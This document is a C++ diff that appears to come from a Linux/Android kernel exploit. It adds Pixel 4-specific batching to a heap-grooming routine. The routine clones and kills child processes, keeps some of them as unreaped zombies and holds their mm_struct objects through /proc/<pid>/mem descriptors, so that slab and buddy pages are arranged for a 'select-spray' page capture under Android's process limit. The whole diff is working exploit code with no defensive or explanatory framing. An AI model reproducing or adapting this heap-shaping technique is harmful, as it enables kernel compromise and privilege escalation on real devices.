@@ -470,6 +470,23 @@ namespace {
         }
     }
 
+    /* Spin until a SIGKILLed child is a zombie, without reaping it, so the
+     * parent keeps the main CPU and cannot let a background mm_struct
+     * allocation into the active slab during a batched Pixel 4 burst. */
+    void wait_for_zombie_noreap_spin(pid_t child) {
+        if (child <= 0) return;
+        for (;;) {
+            siginfo_t info{};
+            const int32_t r = waitid(P_PID, static_cast<id_t>(child), &info,
+                                     WEXITED | WNOWAIT | WNOHANG);
+            if (r == 0 && info.si_pid == static_cast<id_t>(child)) return;
+            if (r < 0 && errno != EINTR) return;
+#if defined(__aarch64__)
+            __asm__ volatile("yield" ::: "memory");
+#endif
+        }
+    }
+
     /* Reap without sleeping on the main CPU.  The exiting children are
      * unpinned and finish __mmput on other CPUs in parallel; busy polling
      * keeps CPU4 free of background mm_struct allocations that would otherwise
@@ -1297,9 +1314,36 @@ namespace {
             pin_sender = pin_pair[0];
             pin_order3_buddy();
         }
-        for (size_t i = 0; i < g_heap.pre_children.size(); i++) {
-            g_heap.pre_children[i] = clone_worker_child();
-            if (user_page_capture) pin_order3_buddy();
+        constexpr size_t kPixel4BurstBatch = 8;
+        if (user_page_capture) {
+            for (size_t i = 0; i < g_heap.pre_children.size(); i++) {
+                g_heap.pre_children[i] = clone_worker_child();
+                pin_order3_buddy();
+            }
+        } else {
+            /* Pixel 4 stays below Android's 32-process phantom limit: create
+             * at most 8 live children per batch, pin each mm_struct with its
+             * /proc/<pid>/mem memfd, then kill/reap all but the retained
+             * zombies before the next batch. */
+            kernel::pin_to_core(static_cast<size_t>(main_cpu()));
+            for (size_t base = 0; base < g_heap.pre_children.size();
+                 base += kPixel4BurstBatch) {
+                const size_t end = std::min(base + kPixel4BurstBatch,
+                                            g_heap.pre_children.size());
+                for (size_t i = base; i < end; i++) {
+                    g_heap.pre_children[i] = clone_worker_child();
+                }
+                for (size_t i = base; i < end; i++) {
+                    g_heap.pre_memfds[i] = open_proc_mem(g_heap.pre_children[i]);
+                    (void) kill(g_heap.pre_children[i], SIGKILL);
+                    if ((i % 4) == 0) {
+                        wait_for_zombie_noreap_spin(g_heap.pre_children[i]);
+                    } else {
+                        kill_and_reap_spin(g_heap.pre_children[i]);
+                        g_heap.pre_children[i] = 0;
+                    }
+                }
+            }
         }
         if (user_page_capture) {
             kernel::pin_to_core(static_cast<size_t>(main_cpu()));
@@ -1342,9 +1386,31 @@ namespace {
             drain_unmovable_order3(512);
             pin_order3_buddy();
         }
-        for (size_t i = 0; i < g_heap.post_children.size(); i++) {
-            g_heap.post_children[i] = clone_worker_child();
-            if (user_page_capture) pin_order3_buddy();
+        if (user_page_capture) {
+            for (size_t i = 0; i < g_heap.post_children.size(); i++) {
+                g_heap.post_children[i] = clone_worker_child();
+                pin_order3_buddy();
+            }
+        } else {
+            for (size_t base = 0; base < g_heap.post_children.size();
+                 base += kPixel4BurstBatch) {
+                const size_t end = std::min(base + kPixel4BurstBatch,
+                                            g_heap.post_children.size());
+                for (size_t i = base; i < end; i++) {
+                    g_heap.post_children[i] = clone_worker_child();
+                }
+                for (size_t i = base; i < end; i++) {
+                    g_heap.post_memfds[i] = open_proc_mem(g_heap.post_children[i]);
+                    (void) kill(g_heap.post_children[i], SIGKILL);
+                    const size_t burst_index = g_heap.pre_children.size() + 1 + i;
+                    if ((burst_index % 4) == 0) {
+                        wait_for_zombie_noreap_spin(g_heap.post_children[i]);
+                    } else {
+                        kill_and_reap_spin(g_heap.post_children[i]);
+                        g_heap.post_children[i] = 0;
+                    }
+                }
+            }
         }
         g_leak_start_read = -1;
         g_leak_start_write = -1;
@@ -1354,45 +1420,51 @@ namespace {
         close(exit_gate[0]);
         g_heap.leak_child_pid = leak_child;
         g_heap.leak_exit_fd = exit_gate[1];
-        for (size_t i = 0; i < g_heap.pre_children.size(); i++) {
-            g_heap.pre_memfds[i] = open_proc_mem(g_heap.pre_children[i]);
-            (void) kill(g_heap.pre_children[i], SIGKILL);
-        }
-        g_heap.leak_memfd = open_proc_mem(leak_child);
-        {
+        auto open_leak_memfd = [&]() {
+            g_heap.leak_memfd = open_proc_mem(leak_child);
             char linkpath[64], target[128] = {0};
             snprintf(linkpath, sizeof(linkpath), "/proc/self/fd/%d", g_heap.leak_memfd);
-            ssize_t rl = readlink(linkpath, target, sizeof(target) - 1);
+            const ssize_t rl = readlink(linkpath, target, sizeof(target) - 1);
             pr_info("[select-spray] leak_memfd=%d pid=%d link=%s\n",
                     g_heap.leak_memfd, leak_child,
                     rl > 0 ? target : "(none)");
-        }
-        for (size_t i = 0; i < g_heap.post_children.size(); i++) {
-            g_heap.post_memfds[i] = open_proc_mem(g_heap.post_children[i]);
-            (void) kill(g_heap.post_children[i], SIGKILL);
-        }
-        /* Keep at least one zombie in every four consecutive child slots.
-         * Each task_struct slab holds 8 objects and sighand/signal hold 15/32,
-         * so every slab allocated during the burst retains a zombie.  Their
-         * order-3 slab pages keep the target mm_struct slab's order-3 buddy
-         * allocated until the reclaim SKBs have captured the target page,
-         * while staying under Android's 32 phantom-process limit. */
-        for (size_t i = 0; i < g_heap.pre_children.size(); i++) {
-            if ((i % 4) == 0) {
-                wait_for_zombie_noreap(g_heap.pre_children[i]);
-            } else {
-                kill_and_reap(g_heap.pre_children[i]);
-                g_heap.pre_children[i] = 0;
+        };
+        if (user_page_capture) {
+            for (size_t i = 0; i < g_heap.pre_children.size(); i++) {
+                g_heap.pre_memfds[i] = open_proc_mem(g_heap.pre_children[i]);
+                (void) kill(g_heap.pre_children[i], SIGKILL);
             }
-        }
-        for (size_t i = 0; i < g_heap.post_children.size(); i++) {
-            const size_t burst_index = g_heap.pre_children.size() + 1 + i;
-            if ((burst_index % 4) == 0) {
-                wait_for_zombie_noreap(g_heap.post_children[i]);
-            } else {
-                kill_and_reap(g_heap.post_children[i]);
-                g_heap.post_children[i] = 0;
+            open_leak_memfd();
+            for (size_t i = 0; i < g_heap.post_children.size(); i++) {
+                g_heap.post_memfds[i] = open_proc_mem(g_heap.post_children[i]);
+                (void) kill(g_heap.post_children[i], SIGKILL);
             }
+            /* Keep at least one zombie in every four consecutive child slots.
+             * Each task_struct slab holds 8 objects and sighand/signal hold
+             * 15/32, so every slab allocated during the burst retains a zombie.
+             * Their order-3 slab pages keep the target mm_struct slab's
+             * order-3 buddy allocated until the reclaim SKBs have captured the
+             * target page, while staying under Android's 32 phantom-process
+             * limit. */
+            for (size_t i = 0; i < g_heap.pre_children.size(); i++) {
+                if ((i % 4) == 0) {
+                    wait_for_zombie_noreap(g_heap.pre_children[i]);
+                } else {
+                    kill_and_reap(g_heap.pre_children[i]);
+                    g_heap.pre_children[i] = 0;
+                }
+            }
+            for (size_t i = 0; i < g_heap.post_children.size(); i++) {
+                const size_t burst_index = g_heap.pre_children.size() + 1 + i;
+                if ((burst_index % 4) == 0) {
+                    wait_for_zombie_noreap(g_heap.post_children[i]);
+                } else {
+                    kill_and_reap(g_heap.post_children[i]);
+                    g_heap.post_children[i] = 0;
+                }
+            }
+        } else {
+            open_leak_memfd();
         }
         {
             const char release = 1;
